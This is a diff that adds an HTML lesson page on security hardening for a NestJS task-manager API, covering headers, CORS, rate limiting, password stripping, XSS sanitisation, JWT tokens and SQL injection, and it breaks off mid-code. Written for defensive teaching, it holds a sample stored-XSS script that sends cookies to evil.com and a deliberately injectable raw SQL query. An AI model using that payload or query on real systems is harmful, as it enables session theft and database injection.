@@ -1,0 +1,935 @@
+<!DOCTYPE html>
+<html lang="en"><head><meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Advanced — Security Hardening</title>
+<style>
+  :root {
+    --blue:#1a73e8; --ink:#202124; --muted:#5f6368;
+    --line:#e0e3e7; --bg:#fff; --code-bg:#f6f8fa;
+    --green:#188038; --orange:#e8710a; --red:#c62828; --purple:#9c27b0;
+  }
+  * { box-sizing:border-box; }
+  body { font-family:-apple-system,Segoe UI,Roboto,Helvetica,Arial,sans-serif;
+         color:var(--ink); line-height:1.65; max-width:900px;
+         margin:0 auto; padding:48px 28px; background:var(--bg); }
+  h1 { font-size:2rem; border-bottom:3px solid var(--red); padding-bottom:.4em; }
+  h2 { font-size:1.5rem; margin-top:2.2em; color:var(--blue);
+       border-bottom:1px solid var(--line); padding-bottom:.3em; }
+  h3 { font-size:1.2rem; margin-top:1.6em; }
+  p, li { font-size:1rem; }
+  code { background:var(--code-bg); padding:.15em .4em; border-radius:4px; font-size:.88em;
+         font-family:SFMono-Regular,Consolas,Menlo,monospace; }
+  pre { background:var(--code-bg); padding:16px; border-radius:8px;
+        overflow-x:auto; border:1px solid var(--line); }
+  pre code { background:none; padding:0; font-size:.87em; line-height:1.55; }
+  table { border-collapse:collapse; width:100%; margin:1.2em 0; font-size:.93rem; }
+  th, td { border:1px solid var(--line); padding:8px 13px; text-align:left; }
+  th { background:#eef3fc; font-weight:600; }
+  tr:nth-child(even) td { background:#fafbfc; }
+  blockquote { border-left:4px solid var(--blue); margin:1.2em 0;
+               padding:.5em 1.2em; background:#f8faff; color:#33373b; border-radius:0 6px 6px 0; }
+  .diagram { text-align:center; margin:1.6em 0; }
+  .diagram svg { max-width:100%; height:auto; border:1px solid var(--line);
+                 border-radius:8px; padding:8px; background:#fff; }
+  hr { border:none; border-top:1px solid var(--line); margin:2.5em 0; }
+  a { color:var(--blue); }
+  .danger { border-left:4px solid var(--red);    background:#fff3f2; padding:.5em 1.2em; border-radius:0 6px 6px 0; margin:1.2em 0; }
+  .warn   { border-left:4px solid var(--orange); background:#fff8f1; padding:.5em 1.2em; border-radius:0 6px 6px 0; margin:1.2em 0; }
+  .tip    { border-left:4px solid var(--green);  background:#f0faf4; padding:.5em 1.2em; border-radius:0 6px 6px 0; margin:1.2em 0; }
+  .rule   { border-left:4px solid var(--purple); background:#faf0ff; padding:.5em 1.2em; border-radius:0 6px 6px 0; margin:1.2em 0; }
+  .fixed  { border-left:4px solid var(--green);  background:#f0faf4; padding:.5em 1.2em; border-radius:0 6px 6px 0; margin:1.2em 0; }
+  .attack { background:#fff3f2; border:1px solid #c62828; border-radius:8px; padding:16px; margin:1em 0; }
+  .attack h4 { color:#c62828; margin-top:0; }
+  .checklist li { list-style:none; padding-left:0; }
+  .checklist li::before { content:"☐ "; color:#1a73e8; font-weight:700; }
+  .checklist li.done::before { content:"✅ "; }
+</style></head><body>
+
+<h1>🔒 Security Hardening — Protecting Your NestJS Backend</h1>
+<p><em>Advanced Track · Module 6 Lesson 16 · ~3.5 hrs · Prerequisite: Lessons 1–15</em></p>
+
+<blockquote>
+<p><strong>Goal:</strong> identify and close every major attack surface in the task-manager API. By the end, every measure in the OWASP API Security Top 10 that applies to your app is addressed — with production-ready code you can copy directly.</p>
+</blockquote>
+
+<hr />
+
+<h2>1. Your Current Attack Surface — Honest Audit</h2>
+
+<p>Before writing a single line, understand what an attacker sees right now:</p>
+
+<!-- DIAGRAM 1: attack surface map -->
+<div class="diagram">
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 760 260" font-family="Segoe UI,Arial,sans-serif">
+  <text x="380" y="22" text-anchor="middle" font-size="13" font-weight="700" fill="#c62828">Current attack surface of the task-manager API</text>
+
+  <rect x="10" y="38" width="740" height="208" rx="8" fill="#fff3f2" stroke="#c62828" stroke-width="1.5"/>
+
+  <rect x="30"  y="56" width="200" height="175" rx="6" fill="#fce8e6" stroke="#c62828" stroke-width="1.2"/>
+  <text x="130" y="76" text-anchor="middle" font-size="10" font-weight="700" fill="#c62828">HTTP Layer</text>
+  <text x="40"  y="96"  font-size="9" fill="#202124">❌ No security headers</text>
+  <text x="40"  y="112" font-size="9" fill="#202124">❌ CORS allows * (all origins)</text>
+  <text x="40"  y="128" font-size="9" fill="#202124">❌ No rate limiting on login</text>
+  <text x="40"  y="144" font-size="9" fill="#202124">❌ No request size limit</text>
+  <text x="40"  y="160" font-size="9" fill="#202124">❌ Swagger exposed in prod</text>
+  <text x="40"  y="176" font-size="9" fill="#202124">❌ Stack traces in 500 errors</text>
+  <text x="40"  y="192" font-size="9" fill="#202124">❌ No HTTPS enforcement</text>
+  <text x="40"  y="212" font-size="9" fill="#202124">❌ No compression</text>
+
+  <rect x="248" y="56" width="200" height="175" rx="6" fill="#fce8e6" stroke="#c62828" stroke-width="1.2"/>
+  <text x="348" y="76" text-anchor="middle" font-size="10" font-weight="700" fill="#c62828">Auth &amp; Data</text>
+  <text x="258" y="96"  font-size="9" fill="#202124">❌ No brute-force protection</text>
+  <text x="258" y="112" font-size="9" fill="#202124">❌ JWT never expires on logout</text>
+  <text x="258" y="128" font-size="9" fill="#202124">❌ Password field in some responses</text>
+  <text x="258" y="144" font-size="9" fill="#202124">❌ No account lockout</text>
+  <text x="258" y="160" font-size="9" fill="#202124">❌ Same error for bad user vs bad pw</text>
+  <text x="258" y="176" font-size="9" fill="#188038">✅ bcrypt cost 12</text>
+  <text x="258" y="192" font-size="9" fill="#188038">✅ JWT signed with secret</text>
+  <text x="258" y="208" font-size="9" fill="#188038">✅ Parameterised queries (Prisma)</text>
+
+  <rect x="466" y="56" width="274" height="175" rx="6" fill="#fce8e6" stroke="#c62828" stroke-width="1.2"/>
+  <text x="603" y="76" text-anchor="middle" font-size="10" font-weight="700" fill="#c62828">Input &amp; Infrastructure</text>
+  <text x="476" y="96"  font-size="9" fill="#202124">❌ No XSS sanitisation on inputs</text>
+  <text x="476" y="112" font-size="9" fill="#202124">❌ No file upload type validation</text>
+  <text x="476" y="128" font-size="9" fill="#202124">❌ Secrets may be in git history</text>
+  <text x="476" y="144" font-size="9" fill="#202124">❌ No npm audit in CI</text>
+  <text x="476" y="160" font-size="9" fill="#202124">❌ DB user may be superuser</text>
+  <text x="476" y="176" font-size="9" fill="#188038">✅ Joi env validation</text>
+  <text x="476" y="192" font-size="9" fill="#188038">✅ class-validator on all DTOs</text>
+  <text x="476" y="208" font-size="9" fill="#188038">✅ Exception filters hide internals</text>
+</svg>
+</div>
+
+<p>The red items are what this lesson fixes. By the end every red entry above becomes green.</p>
+
+<hr />
+
+<h2>2. Install Security Packages</h2>
+
+<pre><code class="language-bash">npm install helmet @nestjs/throttler compression
+npm install class-sanitizer reflect-metadata
+npm install -D @types/compression
+</code></pre>
+
+<hr />
+
+<h2>3. The Hardened <code>main.ts</code> — Apply Everything at the Entry Point</h2>
+
+<p>Most security middleware is applied once in <code>main.ts</code>. Here's the complete hardened version with every measure explained inline:</p>
+
+<pre><code class="language-typescript">// src/main.ts  —  SECURED VERSION
+import { NestFactory }         from '@nestjs/core';
+import { AppModule }           from './app.module';
+import { ConfigService }       from '@nestjs/config';
+import { ValidationPipe }      from '@nestjs/common';
+import { DocumentBuilder, SwaggerModule } from '@nestjs/swagger';
+import * as helmet             from 'helmet';
+import * as compression        from 'compression';
+import { HttpExceptionFilter }   from './common/filters/http-exception.filter';
+import { PrismaExceptionFilter } from './common/filters/prisma-exception.filter';
+import { AllExceptionsFilter }   from './common/filters/all-exceptions.filter';
+
+async function bootstrap() {
+  const app    = await NestFactory.create(AppModule, {
+    logger: ['error', 'warn'],           // suppress verbose logs in production
+  });
+  const config = app.get(ConfigService);
+  const port   = config.get&lt;number&gt;('app.port', 3000);
+  const isProd = config.get&lt;string&gt;('app.nodeEnv') === 'production';
+
+  // ── 1. Security headers (Helmet) ───────────────────────────────
+  app.use(helmet({
+    contentSecurityPolicy: isProd ? undefined : false, // CSP in prod only (breaks Swagger in dev)
+    crossOriginEmbedderPolicy: false,                  // needed for Swagger UI embeds
+  }));
+
+  // ── 2. CORS — allow only known origins ─────────────────────────
+  const allowedOrigins = config.get&lt;string&gt;('app.allowedOrigins', '')
+    .split(',')
+    .map(o => o.trim())
+    .filter(Boolean);
+
+  app.enableCors({
+    origin: isProd
+      ? (origin, cb) => {
+          if (!origin || allowedOrigins.includes(origin)) cb(null, true);
+          else cb(new Error(`CORS blocked: ${origin}`));
+        }
+      : true,                                          // dev: allow all
+    methods:     ['GET', 'POST', 'PATCH', 'DELETE', 'OPTIONS'],
+    credentials: true,                                 // allow cookies / auth headers
+  });
+
+  // ── 3. Compression ─────────────────────────────────────────────
+  app.use(compression());                              // gzip responses > 1KB
+
+  // ── 4. Request body size limit ─────────────────────────────────
+  // Default is 100KB — prevents large-payload DoS
+  // Raise to 10MB only for file-upload routes (handle per-route with Multer limits)
+  app.use(express.json({ limit: '100kb' }));
+  app.use(express.urlencoded({ limit: '100kb', extended: true }));
+
+  // ── 5. Global Validation Pipe ──────────────────────────────────
+  app.useGlobalPipes(new ValidationPipe({
+    whitelist:            true,   // strip properties not in DTO
+    forbidNonWhitelisted: true,   // throw 400 if unknown properties sent
+    transform:            true,   // auto-convert types (string "1" → number 1)
+    transformOptions:     { enableImplicitConversion: true },
+  }));
+
+  // ── 6. Global Exception Filters ────────────────────────────────
+  app.useGlobalFilters(
+    new PrismaExceptionFilter(),
+    new HttpExceptionFilter(),
+    new AllExceptionsFilter(),
+  );
+
+  // ── 7. Swagger — dev only ──────────────────────────────────────
+  if (!isProd) {
+    const swaggerConfig = new DocumentBuilder()
+      .setTitle('Task Manager API')
+      .setDescription('Development — not available in production')
+      .setVersion('1.0')
+      .addBearerAuth()
+      .build();
+    SwaggerModule.setup('api', app, SwaggerModule.createDocument(app, swaggerConfig));
+    console.log(`Swagger: http://localhost:${port}/api`);
+  }
+
+  await app.listen(port, '0.0.0.0');
+  console.log(`Server: http://localhost:${port}  [${config.get('app.nodeEnv')}]`);
+}
+bootstrap();
+</code></pre>
+
+<p>Add <code>ALLOWED_ORIGINS</code> to your env files:</p>
+<pre><code class="language-bash"># .env.production
+ALLOWED_ORIGINS=https://yourdomain.com,https://app.yourdomain.com
+
+# .env.development
+ALLOWED_ORIGINS=http://localhost:3001,http://localhost:5173
+</code></pre>
+
+<hr />
+
+<h2>4. Security Headers — What Helmet Does</h2>
+
+<!-- DIAGRAM 2: helmet headers -->
+<div class="diagram">
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 760 250" font-family="Segoe UI,Arial,sans-serif">
+  <text x="380" y="22" text-anchor="middle" font-size="13" font-weight="700" fill="#1a73e8">Helmet — HTTP security headers added to every response</text>
+
+  <rect x="10" y="38" width="360" height="200" rx="8" fill="#f6f8fa" stroke="#e0e3e7" stroke-width="1.5"/>
+  <text x="190" y="58" text-anchor="middle" font-size="11" font-weight="700" fill="#5f6368">Without Helmet</text>
+  <text x="28" y="78"  font-size="9.5" fill="#c62828" font-family="SFMono-Regular,Consolas,monospace">X-Powered-By: Express</text>
+  <text x="28" y="96"  font-size="9"   fill="#5f6368">↑ tells attackers your stack</text>
+  <text x="28" y="118" font-size="9.5" fill="#c62828" font-family="SFMono-Regular,Consolas,monospace"># No Content-Security-Policy</text>
+  <text x="28" y="134" font-size="9"   fill="#5f6368">↑ XSS scripts can run freely</text>
+  <text x="28" y="156" font-size="9.5" fill="#c62828" font-family="SFMono-Regular,Consolas,monospace"># No X-Frame-Options</text>
+  <text x="28" y="172" font-size="9"   fill="#5f6368">↑ clickjacking attacks possible</text>
+  <text x="28" y="194" font-size="9.5" fill="#c62828" font-family="SFMono-Regular,Consolas,monospace"># No Strict-Transport-Security</text>
+  <text x="28" y="210" font-size="9"   fill="#5f6368">↑ HTTPS not enforced by browser</text>
+
+  <rect x="390" y="38" width="360" height="200" rx="8" fill="#f0faf4" stroke="#188038" stroke-width="1.5"/>
+  <text x="570" y="58" text-anchor="middle" font-size="11" font-weight="700" fill="#188038">With Helmet ✓</text>
+  <text x="408" y="78"  font-size="9.5" fill="#188038" font-family="SFMono-Regular,Consolas,monospace">X-Powered-By: [removed]</text>
+  <text x="408" y="94"  font-size="9.5" fill="#188038" font-family="SFMono-Regular,Consolas,monospace">Content-Security-Policy: default-src 'self'</text>
+  <text x="408" y="110" font-size="9.5" fill="#188038" font-family="SFMono-Regular,Consolas,monospace">X-Frame-Options: SAMEORIGIN</text>
+  <text x="408" y="126" font-size="9.5" fill="#188038" font-family="SFMono-Regular,Consolas,monospace">Strict-Transport-Security: max-age=…</text>
+  <text x="408" y="142" font-size="9.5" fill="#188038" font-family="SFMono-Regular,Consolas,monospace">X-Content-Type-Options: nosniff</text>
+  <text x="408" y="158" font-size="9.5" fill="#188038" font-family="SFMono-Regular,Consolas,monospace">X-DNS-Prefetch-Control: off</text>
+  <text x="408" y="174" font-size="9.5" fill="#188038" font-family="SFMono-Regular,Consolas,monospace">Referrer-Policy: no-referrer</text>
+  <text x="408" y="190" font-size="9.5" fill="#188038" font-family="SFMono-Regular,Consolas,monospace">Permissions-Policy: camera=(), …</text>
+  <text x="570" y="228" text-anchor="middle" font-size="9" fill="#5f6368">14 headers added in one line of code</text>
+</svg>
+</div>
+
+<hr />
+
+<h2>5. Rate Limiting — Protect Auth Endpoints from Brute Force</h2>
+
+<p>Install and configure <code>@nestjs/throttler</code> with Redis storage so limits survive across multiple app instances:</p>
+
+<pre><code class="language-bash">npm install @nestjs/throttler @nest-lab/throttler-storage-redis ioredis
+</code></pre>
+
+<pre><code class="language-typescript">// src/app.module.ts — add ThrottlerModule
+import { ThrottlerModule, ThrottlerGuard } from '@nestjs/throttler';
+import { ThrottlerStorageRedisService }    from '@nest-lab/throttler-storage-redis';
+import { APP_GUARD } from '@nestjs/core';
+
+@Module({
+  imports: [
+    ThrottlerModule.forRootAsync({
+      imports:    [ConfigModule],
+      inject:     [ConfigService],
+      useFactory: (config: ConfigService) => ({
+        throttlers: [
+          {
+            name:  'short',         // burst protection
+            ttl:   60_000,          // 1 minute window (ms)
+            limit: 20,              // max 20 requests per minute (default)
+          },
+          {
+            name:  'long',          // sustained protection
+            ttl:   3_600_000,       // 1 hour window
+            limit: 500,             // max 500 per hour
+          },
+        ],
+        storage: new ThrottlerStorageRedisService({
+          host: config.get('redis.host', 'localhost'),
+          port: config.get('redis.port', 6379),
+        }),
+      }),
+    }),
+    // ... other modules
+  ],
+  providers: [
+    { provide: APP_GUARD, useClass: ThrottlerGuard },  // apply globally
+  ],
+})
+export class AppModule {}
+</code></pre>
+
+<p>Apply stricter limits to the auth endpoints — brute-force attacks target login specifically:</p>
+
+<pre><code class="language-typescript">// src/modules/auth/auth.controller.ts
+import { Throttle, SkipThrottle } from '@nestjs/throttler';
+
+@Controller('auth')
+export class AuthController {
+
+  // Login: max 5 attempts per minute per IP
+  @Post('login')
+  @Public()
+  @Throttle({ short: { ttl: 60_000, limit: 5 } })   // override global default
+  @UseGuards(LocalAuthGuard)
+  login(@Req() req: any) {
+    return this.authService.login(req.user);
+  }
+
+  // Register: max 3 per minute (prevent account farming)
+  @Post('register')
+  @Public()
+  @Throttle({ short: { ttl: 60_000, limit: 3 } })
+  register(@Body() dto: RegisterDto) {
+    return this.authService.register(dto.email, dto.password, dto.name);
+  }
+
+  // Health check: skip throttling entirely
+  @Get('me')
+  @SkipThrottle()
+  getMe(@GetUser() user: JwtPayload) {
+    return user;
+  }
+}
+</code></pre>
+
+<blockquote>
+<p><strong>Why Redis for throttling?</strong> The default in-memory storage resets when the app restarts and doesn't work across multiple instances. If you run 3 app containers, an attacker can send 5 login attempts to each container — 15 total — and bypass the limit. Redis-backed storage shares the counter across all instances.</p>
+</blockquote>
+
+<!-- DIAGRAM 3: rate limit protection -->
+<div class="diagram">
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 760 190" font-family="Segoe UI,Arial,sans-serif">
+  <defs>
+    <marker id="arr" markerWidth="9" markerHeight="9" refX="7" refY="3" orient="auto"><path d="M0,0 L7,3 L0,6 Z" fill="#1a73e8"/></marker>
+    <marker id="arrr" markerWidth="9" markerHeight="9" refX="7" refY="3" orient="auto"><path d="M0,0 L7,3 L0,6 Z" fill="#c62828"/></marker>
+    <marker id="arrg" markerWidth="9" markerHeight="9" refX="7" refY="3" orient="auto"><path d="M0,0 L7,3 L0,6 Z" fill="#188038"/></marker>
+  </defs>
+  <text x="380" y="22" text-anchor="middle" font-size="13" font-weight="700" fill="#1a73e8">Brute-force protection — rate limit on login</text>
+
+  <rect x="20"  y="45" width="100" height="110" rx="6" fill="#fce8e6" stroke="#c62828" stroke-width="1.5"/>
+  <text x="70"  y="68" text-anchor="middle" font-size="10" font-weight="700" fill="#c62828">Attacker</text>
+  <text x="70"  y="86" text-anchor="middle" font-size="9"  fill="#5f6368">tries 1000</text>
+  <text x="70"  y="100" text-anchor="middle" font-size="9" fill="#5f6368">passwords</text>
+  <text x="70"  y="114" text-anchor="middle" font-size="9" fill="#5f6368">per minute</text>
+
+  <rect x="195" y="50" width="150" height="100" rx="6" fill="#fff8f1" stroke="#e8710a" stroke-width="1.5"/>
+  <text x="270" y="74" text-anchor="middle" font-size="10" font-weight="700" fill="#e8710a">ThrottlerGuard</text>
+  <text x="270" y="92" text-anchor="middle" font-size="9" fill="#202124">count requests in Redis</text>
+  <text x="270" y="107" text-anchor="middle" font-size="9" fill="#c62828">request 6+: 429 Too Many</text>
+  <text x="270" y="122" text-anchor="middle" font-size="9" fill="#5f6368">Retry-After: 60s header</text>
+
+  <rect x="420" y="50" width="130" height="100" rx="6" fill="#e8f5e9" stroke="#188038" stroke-width="1.5"/>
+  <text x="485" y="74" text-anchor="middle" font-size="11" font-weight="700" fill="#188038">Only 5 requests</text>
+  <text x="485" y="92" text-anchor="middle" font-size="10" fill="#202124">reach the auth</text>
+  <text x="485" y="107" text-anchor="middle" font-size="10" fill="#202124">logic per minute</text>
+  <text x="485" y="125" text-anchor="middle" font-size="9" fill="#188038">attacker blocked ✓</text>
+
+  <rect x="620" y="60" width="120" height="80" rx="6" fill="#e8f0fe" stroke="#1a73e8" stroke-width="1.5"/>
+  <text x="680" y="84" text-anchor="middle" font-size="10" fill="#202124">Redis counter</text>
+  <text x="680" y="100" text-anchor="middle" font-size="9" fill="#5f6368">shared across</text>
+  <text x="680" y="114" text-anchor="middle" font-size="9" fill="#5f6368">all instances</text>
+
+  <path d="M120,100 H193" stroke="#c62828" stroke-width="1.5" fill="none" marker-end="url(#arrr)"/>
+  <path d="M345,100 H418" stroke="#188038" stroke-width="1.5" fill="none" marker-end="url(#arrg)"/>
+  <path d="M550,100 H618" stroke="#1a73e8" stroke-width="1.3" fill="none" stroke-dasharray="4 2" marker-end="url(#arr)"/>
+</svg>
+</div>
+
+<hr />
+
+<h2>6. Preventing Password Exposure — Always Strip It from Responses</h2>
+
+<div class="attack">
+<h4>🚨 Attack: Accidental Password Disclosure</h4>
+<p>If <code>findAll()</code> returns raw <code>User[]</code> objects that include a <code>password</code> field, and your controller returns them directly, every API response leaks password hashes. A clever attacker can collect thousands of hashes and crack weak ones offline.</p>
+</div>
+
+<p>Three layers of protection — use all three:</p>
+
+<h3>Layer 1 — Exclude at query time (always select specific fields)</h3>
+<pre><code class="language-typescript">// users.repository.ts
+private readonly safeSelect = {
+  id:        true,
+  email:     true,
+  name:      true,
+  role:      true,
+  createdAt: true,
+  // password: false  ← intentionally omitted — never fetched
+} satisfies Prisma.UserSelect;
+
+findAll() {
+  return this.prisma.user.findMany({ select: this.safeSelect });
+}
+
+findById(id: number) {
+  return this.prisma.user.findUnique({ where: { id }, select: this.safeSelect });
+}
+
+// When you DO need the password (login only):
+findByEmailWithPassword(email: string) {
+  return this.prisma.user.findUnique({ where: { email } });  // no select — gets everything
+}
+</code></pre>
+
+<h3>Layer 2 — Class-transformer <code>@Exclude()</code> on the entity</h3>
+<pre><code class="language-typescript">// src/modules/users/entities/user.entity.ts
+import { Exclude, Expose } from 'class-transformer';
+
+export class UserEntity {
+  @Expose() id:        number;
+  @Expose() email:     string;
+  @Expose() name:      string | null;
+  @Expose() role:      string;
+  @Expose() createdAt: Date;
+
+  @Exclude()                         // ← never appears in serialized output
+  password: string;
+
+  constructor(partial: Partial&lt;UserEntity&gt;) {
+    Object.assign(this, partial);
+  }
+}
+</code></pre>
+
+<pre><code class="language-typescript">// users.controller.ts — wrap every user response
+@Get('me')
+async getMe(@GetUser('id') userId: number) {
+  const user = await this.usersService.findById(userId);
+  return new UserEntity(user);        // ClassSerializerInterceptor strips @Exclude fields
+}
+</code></pre>
+
+<pre><code class="language-typescript">// main.ts — enable ClassSerializerInterceptor globally
+import { ClassSerializerInterceptor } from '@nestjs/common';
+import { Reflector }                  from '@nestjs/core';
+
+app.useGlobalInterceptors(new ClassSerializerInterceptor(app.get(Reflector)));
+</code></pre>
+
+<h3>Layer 3 — Explicit response DTO (final safety net)</h3>
+<pre><code class="language-typescript">// src/modules/users/dto/user-response.dto.ts
+export class UserResponseDto {
+  id:        number;
+  email:     string;
+  name:      string | null;
+  role:      string;
+  createdAt: Date;
+  // password is simply not in this type — TypeScript enforces it
+}
+</code></pre>
+
+<hr />
+
+<h2>7. Input Sanitisation — Stop XSS Before It Starts</h2>
+
+<div class="attack">
+<h4>🚨 Attack: Stored XSS</h4>
+<p>A user creates a task with title <code>&lt;script&gt;fetch('https://evil.com?c='+document.cookie)&lt;/script&gt;</code>. The backend stores it. The frontend renders it unsanitised. Every user who sees that task list gets their session cookie stolen.</p>
+</div>
+
+<p>The backend should sanitise HTML from all string inputs before storing them. <code>class-sanitizer</code> integrates with <code>class-validator</code>:</p>
+
+<pre><code class="language-bash">npm install class-sanitizer
+</code></pre>
+
+<pre><code class="language-typescript">// src/modules/tasks/dto/create-task.dto.ts
+import { IsString, IsNotEmpty, IsOptional, MaxLength } from 'class-validator';
+import { Trim, Escape }    from 'class-sanitizer';      // ← sanitizer decorators
+import { ApiProperty }     from '@nestjs/swagger';
+
+export class CreateTaskDto {
+  @ApiProperty({ example: 'Buy groceries' })
+  @Trim()                              // remove leading/trailing whitespace
+  @Escape()                            // convert &lt; &gt; &amp; " ' to HTML entities
+  @IsString()
+  @IsNotEmpty()
+  @MaxLength(200)
+  title: string;
+
+  @ApiPropertyOptional({ example: 'Milk, eggs, bread' })
+  @Trim()
+  @Escape()
+  @IsString()
+  @IsOptional()
+  @MaxLength(2000)
+  description?: string;
+}
+</code></pre>
+
+<pre><code class="language-typescript">// main.ts — enable sanitization alongside validation
+import { sanitize } from 'class-sanitizer';
+
+app.useGlobalPipes(new ValidationPipe({
+  whitelist:            true,
+  forbidNonWhitelisted: true,
+  transform:            true,
+  transformOptions:     { enableImplicitConversion: true },
+  // Run sanitizer before validation
+  exceptionFactory:     (errors) => new BadRequestException(errors),
+}));
+
+// Add sanitize call — NestJS ValidationPipe doesn't call it automatically
+// Solution: extend ValidationPipe
+</code></pre>
+
+<pre><code class="language-typescript">// src/common/pipes/sanitize-validation.pipe.ts
+import { ValidationPipe, BadRequestException } from '@nestjs/common';
+import { sanitize } from 'class-sanitizer';
+
+export class SanitizeValidationPipe extends ValidationPipe {
+  async transform(value: any, metadata: any) {
+    // Sanitize first, then validate
+    if (value &amp;&amp; typeof value === 'object') {
+      sanitize(value);
+    }
+    return super.transform(value, metadata);
+  }
+}
+</code></pre>
+
+<hr />
+
+<h2>8. JWT Security — Hardening the Token Lifecycle</h2>
+
+<!-- DIAGRAM 4: JWT security layers -->
+<div class="diagram">
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 760 175" font-family="Segoe UI,Arial,sans-serif">
+  <text x="380" y="22" text-anchor="middle" font-size="13" font-weight="700" fill="#1a73e8">JWT security checklist</text>
+
+  <rect x="10"  y="40" width="224" height="120" rx="6" fill="#e8f5e9" stroke="#188038" stroke-width="1.5"/>
+  <text x="122" y="60" text-anchor="middle" font-size="10" font-weight="700" fill="#188038">Secret strength</text>
+  <text x="22"  y="80"  font-size="9" fill="#202124">✅ 32+ random characters</text>
+  <text x="22"  y="96"  font-size="9" fill="#202124">✅ Generated via openssl rand</text>
+  <text x="22"  y="112" font-size="9" fill="#202124">✅ Different per environment</text>
+  <text x="22"  y="128" font-size="9" fill="#202124">✅ Rotatable without downtime</text>
+  <text x="22"  y="144" font-size="9" fill="#c62828">❌ Never hardcoded in source</text>
+
+  <rect x="248" y="40" width="224" height="120" rx="6" fill="#e8f5e9" stroke="#188038" stroke-width="1.5"/>
+  <text x="360" y="60" text-anchor="middle" font-size="10" font-weight="700" fill="#188038">Token settings</text>
+  <text x="260" y="80"  font-size="9" fill="#202124">✅ Short expiry: 15m access + 7d refresh</text>
+  <text x="260" y="96"  font-size="9" fill="#202124">✅ Algorithm: HS256 (or RS256 for multi-svc)</text>
+  <text x="260" y="112" font-size="9" fill="#202124">✅ Include iat (issued-at) in payload</text>
+  <text x="260" y="128" font-size="9" fill="#202124">✅ Include minimal payload (no PII)</text>
+  <text x="260" y="144" font-size="9" fill="#c62828">❌ Never put password hash in payload</text>
+
+  <rect x="486" y="40" width="264" height="120" rx="6" fill="#e8f5e9" stroke="#188038" stroke-width="1.5"/>
+  <text x="618" y="60" text-anchor="middle" font-size="10" font-weight="700" fill="#188038">Transmission</text>
+  <text x="498" y="80"  font-size="9" fill="#202124">✅ Bearer token in Authorization header</text>
+  <text x="498" y="96"  font-size="9" fill="#202124">✅ HTTPS only in production</text>
+  <text x="498" y="112" font-size="9" fill="#202124">✅ Never in URL query params</text>
+  <text x="498" y="128" font-size="9" fill="#202124">✅ CORS restricts who can send requests</text>
+  <text x="498" y="144" font-size="9" fill="#c62828">❌ Never stored in localStorage (XSS risk)</text>
+</svg>
+</div>
+
+<h3>Access Token + Refresh Token Pattern</h3>
+
+<p>Short-lived access tokens (15 minutes) limit the damage if a token is stolen. A refresh token (7 days) allows the client to get a new access token without re-entering credentials:</p>
+
+<pre><code class="language-typescript">// src/modules/auth/auth.service.ts — add refresh token support
+import { Injectable } from '@nestjs/common';
+import { JwtService } from '@nestjs/jwt';
+import { ConfigService } from '@nestjs/config';
+
+@Injectable()
+export class AuthService {
+  constructor(
+    private readonly jwtService:   JwtService,
+    private readonly config:       ConfigService,
+    private readonly usersService: UsersService,
+  ) {}
+
+  async login(user: { id: number; email: string; role: string }) {
+    return {
+      access_token:  this.signAccess(user),
+      refresh_token: this.signRefresh(user),
+    };
+  }
+
+  async refreshTokens(userId: number) {
+    const user = await this.usersService.findById(userId);
+    if (!user) throw new UnauthorizedException();
+    return {
+      access_token:  this.signAccess(user),
+      refresh_token: this.signRefresh(user),
+    };
+  }
+
+  private signAccess(user: { id: number; email: string }) {
+    return this.jwtService.sign(
+      { sub: user.id, email: user.email, type: 'access' },
+      { expiresIn: '15m' },                               // ← short
+    );
+  }
+
+  private signRefresh(user: { id: number; email: string }) {
+    return this.jwtService.sign(
+      { sub: user.id, type: 'refresh' },
+      {
+        expiresIn: '7d',
+        secret: this.config.getOrThrow('jwt.refreshSecret'), // ← different secret!
+      },
+    );
+  }
+}
+</code></pre>
+
+<pre><code class="language-bash"># .env — add refresh secret
+JWT_REFRESH_SECRET=another-completely-different-random-32-char-string
+</code></pre>
+
+<hr />
+
+<h2>9. Preventing SQL Injection</h2>
+
+<div class="tip">
+<p>✅ <strong>Prisma protects you by default.</strong> Every Prisma query method (<code>findMany</code>, <code>create</code>, <code>update</code>, etc.) uses parameterised queries under the hood — user input is always a bound parameter, never spliced into SQL. You get SQL injection protection for free as long as you use the Prisma client API.</p>
+</div>
+
+<div class="danger">
+<p>🚨 <strong>Raw SQL is your risk surface.</strong> The <strong>only</strong> place SQL injection is possible in a Prisma app is when you use <code>$queryRawUnsafe</code> or <code>$executeRawUnsafe</code> with string concatenation. Never do this:</p>
+</div>
+
+<pre><code class="language-typescript">// ❌ DANGEROUS — SQL injection possible
+const rows = await prisma.$queryRawUnsafe(
+  `SELECT * FROM "Task" WHERE title = '${userInput}'`  // NEVER do this
+);
+
+// ✅ SAFE — tagged template parameterises automatically
+const rows = await prisma.$queryRaw`
+  SELECT * FROM "Task" WHERE title = ${userInput}
+`;
+
+// ✅ SAFE — positional parameter with $queryRawUnsafe
+const rows = await prisma.$queryRawUnsafe(
+  `SELECT * FROM "Task" WHERE title = $1`,
+  userInput,    // bound parameter — not concatenated
+);
+</code></pre>
+
+<hr />
+
+<h2>10. Hiding Sensitive Error Details</h2>
+
+<p>Your <code>AllExceptionsFilter</code> already hides raw errors from clients. Make sure it also strips Prisma-specific details that reveal your schema:</p>
+
+<pre><code class="language-typescript">// src/common/filters/all-exceptions.filter.ts — hardened version
+import {
+  ExceptionFilter, Catch, ArgumentsHost,
+  HttpException, HttpStatus, Logger,
+} from '@nestjs/common';
+import { ConfigService }  from '@nestjs/config';
+import { Response }       from 'express';
+
+@Catch()
+export class AllExceptionsFilter implements ExceptionFilter {
+  private readonly logger = new Logger('GlobalException');
+
+  constructor(private readonly config: ConfigService) {}
+
+  catch(exception: unknown, host: ArgumentsHost) {
+    const ctx    = host.switchToHttp();
+    const res    = ctx.getResponse&lt;Response&gt;();
+    const req    = ctx.getRequest();
+    const isProd = this.config.get('app.nodeEnv') === 'production';
+
+    const status = exception instanceof HttpException
+      ? exception.getStatus()
+      : HttpStatus.INTERNAL_SERVER_ERROR;
+
+    const message = exception instanceof HttpException
+      ? exception.message
+      : 'An unexpected error occurred';    // safe message — never expose raw error in prod
+
+    // Log the REAL error with full detail for your team
+    this.logger.error({
+      message:    (exception as Error)?.message,
+      stack:      isProd ? undefined : (exception as Error)?.stack,  // no stacks in prod logs
+      path:       req.url,
+      method:     req.method,
+      statusCode: status,
